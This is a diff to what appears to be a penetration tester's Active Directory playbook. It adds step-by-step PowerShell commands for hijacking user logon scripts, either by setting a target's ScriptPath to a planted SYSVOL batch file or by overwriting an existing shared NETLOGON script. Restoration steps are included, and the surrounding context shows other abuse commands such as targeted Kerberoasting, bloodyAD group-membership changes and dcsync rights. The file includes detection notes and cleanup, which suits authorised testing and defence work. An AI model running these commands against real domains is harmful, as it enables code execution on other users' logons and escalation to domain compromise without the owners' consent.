@@ -30,6 +30,30 @@ certipy shadow auto -u '<Username>@<Domain>' -p '<Password>' -dc-ip <DCIP> -acco
 targetedKerberoast -d <Domain> -u '<Username>' -p '<Password>' --dc-ip <DCIP> --request-user '<TargetUser>' -o targeted.txt
 - [ ] The hash cracked as in :Pb kerberoasting, or pre-authentication turned off as in :Pb asrep
 
+## Logon scripts: Script-Path on a user
+- [ ] WriteProperty on Script-Path, or suitable GenericWrite, on <TargetUser>; a suitable subsequent user logon executes the script
+- [ ] A writable script location readable by that user; a relative path resolves below the domain's NETLOGON scripts folder
+From a Windows shell with the ActiveDirectory module:
+Get-ADUser -Identity '<TargetUser>' -Properties ScriptPath | Select-Object SamAccountName,ScriptPath
+Get-ADUser -Identity '<TargetUser>' -Properties ScriptPath | Export-Clixml .\scriptpath-before.xml
+New-Item -ItemType Directory -Path '\\<DCHost>\SYSVOL\<Domain>\scripts\THE-FOLDER' -Force
+Copy-Item -LiteralPath .\THE-SCRIPT.bat -Destination '\\<DCHost>\SYSVOL\<Domain>\scripts\THE-FOLDER\THE-SCRIPT.bat'
+Set-ADUser -Identity '<TargetUser>' -ScriptPath 'THE-FOLDER\THE-SCRIPT.bat'
+Get-ADUser -Identity '<TargetUser>' -Properties ScriptPath | Select-Object SamAccountName,ScriptPath
+- [ ] A harmless marker first where possible; execution needs a real logon by <TargetUser>, not a directory write or gpupdate
+- [ ] An absolute local or UNC ScriptPath is also valid when that exact location is writable and the logging-on user can read it
+- [ ] Nothing runs: check the saved attribute, script syntax, NETLOGON path, share and NTFS permissions, and whether the account actually logged on
+- [ ] A GPO logon or PowerShell script configured in a GPO is a different primitive: :Pb gpo-abuse
+
+## Logon scripts: overwrite an existing NETLOGON or SYSVOL file
+- [ ] An existing ScriptPath or startup script already references the file; changing its bytes needs no user-attribute write
+- [ ] The original bytes saved before replacement, and the original functionality retained where practical
+Copy-Item -LiteralPath '\\<DCHost>\SYSVOL\<Domain>\scripts\THE-SCRIPT.bat' -Destination .\THE-SCRIPT.bat.original
+Copy-Item -LiteralPath .\THE-SCRIPT.bat -Destination '\\<DCHost>\SYSVOL\<Domain>\scripts\THE-SCRIPT.bat'
+- [ ] For a script in a subfolder, preserve its actual path relative to scripts; confirm the reference before replacing it
+- [ ] Wait for the affected user's next suitable logon; other users may execute the same shared script
+- [ ] Detection: ScriptPath changes, new SYSVOL files, changed script hashes and unexpected logon processes are all observable
+
 ## AddMember or AddSelf on a group
 bloodyAD --host <DCIP> -d <Domain> -u '<Username>' -p '<Password>' add groupMember '<Group>' '<Username>'
 net rpc group addmem '<Group>' '<Username>' -U '<Domain>/<Username>%<Password>' -S <DCIP>
@@ -70,6 +94,12 @@ Add-DomainObjectAcl -TargetIdentity '<Group>' -PrincipalIdentity '<Username>' -R
 bloodyAD --host <DCIP> -d <Domain> -u '<Username>' -p '<Password>' remove groupMember '<Group>' '<Username>'
 bloodyAD --host <DCIP> -d <Domain> -u '<Username>' -p '<Password>' remove genericAll '<Group>' '<Username>'
 bloodyAD --host <DCIP> -d <Domain> -u '<Username>' -p '<Password>' remove dcsync '<Username>'
+- [ ] ScriptPath restored to its saved value, including an empty value; clearing it alone does not remove an uploaded script
+$before = Import-Clixml .\scriptpath-before.xml
+Set-ADUser -Identity '<TargetUser>' -ScriptPath $before.ScriptPath
+- [ ] An overwritten script restored from its original bytes; a new script I added removed
+Copy-Item -LiteralPath .\THE-SCRIPT.bat.original -Destination '\\<DCHost>\SYSVOL\<Domain>\scripts\THE-SCRIPT.bat'
+Remove-Item -LiteralPath '\\<DCHost>\SYSVOL\<Domain>\scripts\THE-FOLDER\THE-SCRIPT.bat' -Force
 - [ ] The owner set back to the one I noted
 - [ ] Every password reset listed for the report: the old one cannot be restored
 - [ ] BloodHound collected again, the new accounts marked Owned, and the paths read again
